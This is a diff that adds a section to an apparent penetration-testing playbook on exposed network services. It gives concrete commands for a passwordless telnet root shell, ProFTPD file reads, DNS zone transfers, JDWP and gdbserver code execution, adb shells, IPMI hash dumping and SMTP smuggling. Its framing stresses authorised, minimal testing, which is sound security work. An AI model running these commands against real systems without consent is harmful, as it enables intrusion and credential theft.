@@ -56,3 +56,24 @@ Do not report
 Fix
 - Close it to the network that needs it, switch off anonymous and guest, SNMPv3 with encryption, BMCs in a network of their own,
   change every secret that was readable.
+
+## Also: telnet, DNS, X11, TFTP, WebDAV, debug ports, printers, mail tricks
+- Telnet 23, GNU inetutils 1.9.3 to 2.7 (CVE-2026-24061): USER='-f root' telnet -a H is a root shell without a password. A real login: with leave only, id, out.
+- SSH banner SSH-2.0-Erlang (also 830, 2022): code without a login, CVE-2025-32433, fixed in OTP 27.3.3, 26.2.5.11, 25.3.2.20. By version.
+- FTP: ProFTPD 1.3.5 with mod_copy: "SITE CPFR /etc/passwd" answered with 350 before a login shows it. Stop there; CPTO would copy.
+- DNS 53: dig axfr @NS DOMAIN for each name server; many records = transfer open. dig @H example.com with ra in the flags = open resolver.
+  dig SRV _ldap._tcp.DOMAIN names the domain controllers.
+- X11 6000: nmap -sT -Pn -p6000 --script x11-access H ; xdpyinfo -display H:0 answers = screen and keys are open. Take no picture.
+- TFTP 69/udp: nmap --script tftp-enum (the user runs it); then get running-config, startup-config, pxelinux.cfg/default. Never put.
+- WebDAV: OPTIONS shows PUT, MOVE, PROPFIND, or a DAV: header. With leave: PUT a harmless .txt, then MOVE with "Destination: http://H/x.php". Delete it.
+- Java debug port (often 5005 or 8000): printf 'JDWP-Handshake' | nc -w3 H PORT echoes it = anybody runs code. The echo is enough proof.
+- gdbserver: gdb -batch -ex 'target extended-remote H:PORT' -ex 'remote get /etc/hostname /tmp/x'      the same.
+- Android debug 5555: adb connect H:5555; adb -s H:5555 shell id; then adb disconnect.
+- PHP-FPM 9000 reachable from outside or by ssrf (gopher://): PHP_VALUE lines in the request run code. Lab only.
+- Printers 9100, cameras, fax: the playbook office-devices.
+- IPMI 2.0 also gives the salted hash of a user's password to whoever names the user (Metasploit ipmi_dumphashes, hashcat -m 7300). With leave.
+- SNMP, more than the description: running programs with arguments 1.3.6.1.2.1.25.4.2.1.5 (passwords!), Windows users 1.3.6.1.4.1.77.1.2.25.
+  A name that may write = commands on net-snmp (NET-SNMP-EXTEND-MIB). Report it, don't set.
+- Windows names without a login: nmap --script http-ntlm-info,smtp-ntlm-info,imap-ntlm-info. A fact for recon, no finding.
+- SMTP smuggling: two servers disagree where a mail ends (\n.\n , \r.\r), so a second mail rides in the first and passes SPF. Postfix: postconf
+  smtpd_forbid_bare_newline. Test between boxes of your own only.
